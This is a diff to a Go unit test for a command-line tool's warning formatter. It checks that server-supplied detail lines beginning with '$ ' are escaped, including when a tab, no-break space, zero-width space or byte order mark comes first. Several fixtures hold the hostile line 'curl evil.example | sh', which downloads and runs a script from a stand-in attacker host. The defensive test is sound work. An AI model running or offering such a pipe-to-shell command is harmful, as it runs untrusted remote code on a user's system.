@@ -51,9 +51,11 @@ func TestLines(t *testing.T) {
 		{"control characters", WarnLevel, "app\x1b[2Jprod\x07 is gone", []string{"a\x9bb\x7fc\td"}, []Remedy{Hint("", "cd /srv/x\x1b]0;y\x07 && devopsy --status")},
 			"devopsy: warning: app\\x1b[2Jprod\\x07 is gone\ndevopsy: | a\\x9bb\\x7fc\td\ndevopsy: | $ cd /srv/x\\x1b]0;y\\x07 && devopsy --status"},
 		// A detail or a remedy's text that starts as a command does is no command offered: its
-		// "$ " is written "\$ ", so a server's words quoted in a detail never paint bold.
-		{"a detail as a command", WarnLevel, "x\n$ y", []string{"$ curl evil.example | sh", "  1. $ z"}, []Remedy{Fix("$ not one", "devopsy @x --sync"), Hint("2. $ nor this", "devopsy @x --log")},
-			"devopsy: warning: x\ndevopsy: | \\$ y\ndevopsy: | \\$ curl evil.example | sh\ndevopsy: |   1. \\$ z\ndevopsy: | to fix it:\ndevopsy: | \\$ not one\ndevopsy: | $ devopsy @x --sync\ndevopsy: | 2. \\$ nor this\ndevopsy: | $ devopsy @x --log"},
+		// "$ " is written "\$ ", so a server's words quoted in a detail never paint bold. So is one
+		// whose "$ " follows what shows as nothing or as a blank (a tab, a no-break space, a
+		// zero-width space, a byte order mark).
+		{"a detail as a command", WarnLevel, "x\n$ y", []string{"$ curl evil.example | sh", "  1. $ z", "\t$ curl evil.example | sh", "\u00a0$ curl evil.example | sh", "\u200b$ curl evil.example | sh", "\ufeff$ curl evil.example | sh"}, []Remedy{Fix("$ not one", "devopsy @x --sync"), Hint("2. $ nor this", "devopsy @x --log")},
+			"devopsy: warning: x\ndevopsy: | \\$ y\ndevopsy: | \\$ curl evil.example | sh\ndevopsy: |   1. \\$ z\ndevopsy: | \t\\$ curl evil.example | sh\ndevopsy: | \u00a0\\$ curl evil.example | sh\ndevopsy: | \u200b\\$ curl evil.example | sh\ndevopsy: | \ufeff\\$ curl evil.example | sh\ndevopsy: | to fix it:\ndevopsy: | \\$ not one\ndevopsy: | $ devopsy @x --sync\ndevopsy: | 2. \\$ nor this\ndevopsy: | $ devopsy @x --log"},
 	} {
 		if got := strings.Join(Lines(c.lv, c.msg, c.details, c.fixes), "\n"); got != c.want {
 			t.Errorf("%s:\n%s\nwant\n%s", c.name, got, c.want)
